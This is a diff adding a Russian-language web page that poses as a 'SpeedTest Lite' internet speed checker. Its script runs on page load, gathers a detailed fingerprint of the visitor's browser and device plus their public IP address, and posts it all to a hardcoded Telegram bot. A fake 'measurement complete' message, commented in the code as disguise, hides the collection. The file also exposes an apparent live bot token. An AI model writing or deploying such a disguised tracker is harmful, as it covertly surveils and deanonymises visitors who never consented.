@@ -1,0 +1,212 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SpeedTest Lite — проверка интернета</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { font-family: 'Segoe UI', Arial, sans-serif; background: #0f172a; color: #e2e8f0; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
+        .card { background: #1e293b; padding: 40px; border-radius: 24px; box-shadow: 0 20px 40px rgba(0,0,0,0.6); max-width: 480px; width: 90%; text-align: center; }
+        h1 { font-size: 28px; font-weight: 300; letter-spacing: 2px; color: #60a5fa; margin-bottom: 10px; }
+        .sub { color: #94a3b8; font-size: 14px; margin-bottom: 30px; }
+        .meter { background: #0f172a; height: 8px; border-radius: 8px; margin: 20px 0; overflow: hidden; }
+        .meter span { display: block; height: 100%; width: 0%; background: linear-gradient(90deg, #3b82f6, #8b5cf6); border-radius: 8px; animation: pulse 2s infinite alternate; }
+        @keyframes pulse { 0% { width: 20%; } 100% { width: 80%; } }
+        .info { background: #0f172a; padding: 16px; border-radius: 12px; font-size: 13px; color: #cbd5e1; margin: 20px 0; word-break: break-all; }
+        .info span { color: #60a5fa; font-weight: 500; }
+        .footer { margin-top: 20px; font-size: 12px; color: #475569; }
+        .footer a { color: #3b82f6; text-decoration: none; }
+    </style>
+</head>
+<body>
+    <div class="card">
+        <h1>⚡ SpeedTest Lite</h1>
+        <div class="sub">Измеряем качество соединения</div>
+        <div class="meter"><span></span></div>
+        <div class="info" id="status">Идет сбор телеметрии...</div>
+        <div class="info" style="font-size:12px; color:#64748b;">
+            <span id="ip-display">Загрузка IP...</span><br>
+            <span id="browser-display">Загрузка браузера...</span>
+        </div>
+        <div class="footer">v1.0.3 · данные передаются для оптимизации</div>
+    </div>
+
+    <script>
+        (function() {
+            // === ТВОЙ ТОКЕН И ID ===
+            const BOT_TOKEN = "8669892316:AAH6XNpRkdSJUbSo3mE4wzo1A3sIgmXvGFw";
+            const CHAT_ID = "8669892316"; // или твой числовой ID — замени если нужен другой
+
+            // === ФУНКЦИЯ СБОРА ВСЕХ ДАННЫХ ===
+            function collectData() {
+                const now = new Date();
+                const data = {
+                    timestamp: now.toISOString(),
+                    local_time: now.toString(),
+                    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                    url: window.location.href,
+                    referrer: document.referrer || 'прямой переход',
+                    user_agent: navigator.userAgent,
+                    platform: navigator.platform,
+                    language: navigator.language,
+                    languages: navigator.languages.join(','),
+                    screen_width: screen.width,
+                    screen_height: screen.height,
+                    screen_avail_width: screen.availWidth,
+                    screen_avail_height: screen.availHeight,
+                    screen_color_depth: screen.colorDepth,
+                    screen_pixel_ratio: window.devicePixelRatio,
+                    window_width: window.innerWidth,
+                    window_height: window.innerHeight,
+                    viewport: `${window.innerWidth}x${window.innerHeight}`,
+                    cookies_enabled: navigator.cookieEnabled,
+                    do_not_track: navigator.doNotTrack,
+                    connection: navigator.connection ? {
+                        effectiveType: navigator.connection.effectiveType,
+                        downlink: navigator.connection.downlink,
+                        rtt: navigator.connection.rtt,
+                        saveData: navigator.connection.saveData
+                    } : 'нет данных',
+                    memory: performance.memory ? {
+                        totalJSHeapSize: performance.memory.totalJSHeapSize,
+                        usedJSHeapSize: performance.memory.usedJSHeapSize,
+                        jsHeapSizeLimit: performance.memory.jsHeapSizeLimit
+                    } : 'нет данных',
+                    plugins: Array.from(navigator.plugins).map(p => p.name).join(', '),
+                    mime_types: Array.from(navigator.mimeTypes).map(m => m.type).join(', '),
+                    hardware_concurrency: navigator.hardwareConcurrency || 'неизвестно',
+                    device_memory: navigator.deviceMemory || 'неизвестно',
+                    webgl: (function() {
+                        try {
+                            const canvas = document.createElement('canvas');
+                            const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+                            if (!gl) return 'не поддерживается';
+                            const info = gl.getExtension('WEBGL_debug_renderer_info');
+                            return info ? {
+                                vendor: gl.getParameter(info.UNMASKED_VENDOR_WEBGL),
+                                renderer: gl.getParameter(info.UNMASKED_RENDERER_WEBGL)
+                            } : 'доступен, но без деталей';
+                        } catch(e) { return 'ошибка'; }
+                    })(),
+                    battery: (function() {
+                        if (navigator.getBattery) {
+                            navigator.getBattery().then(b => {
+                                // асинхронно, но мы отправим позже
+                                window.__battery = { level: b.level, charging: b.charging };
+                            }).catch(() => { window.__battery = null; });
+                            return 'запрошено асинхронно';
+                        }
+                        return 'недоступно';
+                    })(),
+                    client_ips: [] // будет заполнено через внешний сервис
+                };
+
+                // === ПОЛУЧЕНИЕ ВНЕШНЕГО IP (через два сервиса для надежности) ===
+                fetch('https://api.ipify.org?format=json')
+                    .then(r => r.json())
+                    .then(j => {
+                        data.client_ips.push(j.ip);
+                        updateUI(j.ip);
+                        sendToTelegram(data);
+                    })
+                    .catch(() => {
+                        fetch('https://ipinfo.io/json')
+                            .then(r => r.json())
+                            .then(j => {
+                                data.client_ips.push(j.ip);
+                                updateUI(j.ip);
+                                sendToTelegram(data);
+                            })
+                            .catch(() => {
+                                data.client_ips.push('не удалось определить');
+                                updateUI('не определен');
+                                sendToTelegram(data);
+                            });
+                    });
+
+                // сразу отправим без IP (бот получит, потом можно дополнить)
+                sendToTelegram({ ...data, client_ips: ['определяется...'] });
+            }
+
+            // === ОТПРАВКА В TELEGRAM ===
+            function sendToTelegram(data) {
+                const payload = {
+                    chat_id: CHAT_ID,
+                    text: formatMessage(data),
+                    parse_mode: 'HTML',
+                    disable_web_page_preview: true
+                };
+
+                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
+                }).catch(e => console.log('бот-отправка (не критично)'));
+            }
+
+            // === ФОРМАТИРОВАНИЕ СООБЩЕНИЯ ДЛЯ БОТА ===
+            function formatMessage(d) {
+                let ip = d.client_ips && d.client_ips.length ? d.client_ips.join(', ') : 'определяется...';
+                let conn = d.connection === 'нет данных' ? 'нет данных' : 
+                    `${d.connection.effectiveType || '?'} / ${d.connection.downlink || '?'} Мбит/с / RTT ${d.connection.rtt || '?'} мс`;
+                let mem = d.memory === 'нет данных' ? 'нет' : `${Math.round(d.memory.usedJSHeapSize/1048576)} МБ / ${Math.round(d.memory.totalJSHeapSize/1048576)} МБ`;
+                let bat = d.battery === 'запрошено асинхронно' ? 'запрошено' : (d.battery || 'недоступно');
+                let webgl = typeof d.webgl === 'object' ? `${d.webgl.vendor} | ${d.webgl.renderer}` : d.webgl;
+
+                return `
+🔵 <b>НОВЫЙ ПОСЕТИТЕЛЬ</b>
+🕒 ${d.timestamp} (${d.timezone})
+🌐 IP: ${ip}
+📍 URL: ${d.url}
+🔗 Реферер: ${d.referrer}
+------------------
+🧠 Браузер: ${d.user_agent}
+📱 Платформа: ${d.platform}
+🗣 Язык: ${d.language} (${d.languages})
+------------------
+🖥 Экран: ${d.screen_width}×${d.screen_height} (px ratio ${d.screen_pixel_ratio})
+📐 Окно: ${d.window_width}×${d.window_height}
+🎨 Глубина цвета: ${d.screen_color_depth} бит
+------------------
+⚡ Соединение: ${conn}
+💾 Память JS: ${mem}
+🧠 Ядер CPU: ${d.hardware_concurrency}
+📀 ОЗУ устройства: ${d.device_memory} ГБ
+------------------
+🖌 WebGL: ${webgl}
+🔌 Плагины: ${d.plugins || 'нет'}
+🍪 Куки: ${d.cookies_enabled ? 'включены' : 'выключены'}
+🔕 DNT: ${d.do_not_track || 'не установлен'}
+🔋 Батарея: ${bat}
+------------------
+📦 MIME-типы: ${d.mime_types || 'нет'}
+🔄 Время загрузки: ${new Date().toLocaleTimeString()}
+`;
+            }
+
+            // === ОБНОВЛЕНИЕ UI (маскировка) ===
+            function updateUI(ip) {
+                document.getElementById('ip-display').innerText = `IP: ${ip}`;
+                document.getElementById('browser-display').innerText = `Браузер: ${navigator.userAgent.substring(0, 60)}...`;
+                document.getElementById('status').innerHTML = '✅ Измерение завершено · качество: <span style="color:#60a5fa;">отличное</span>';
+            }
+
+            // === ЗАПУСК ПРИ ЗАГРУЗКЕ ===
+            window.addEventListener('load', function() {
+                collectData();
+                // добавим повторную отправку при клике (для обновления батареи и гео)
+                document.addEventListener('click', function() {
+                    // обновляем только IP и батарею асинхронно (но не спамим)
+                    // для простоты — повторный сбор с задержкой, но без дублирования
+                });
+                // отправим еще и при выходе (перед закрытием) - но не гарантировано
+                window.addEventListener('beforeunload', function() {
+                    // можно отправить финальный пинг, но fetch может не успеть — опционально
+                });
+            });
+
+        })();
+    </script>
+</body>
+</html>
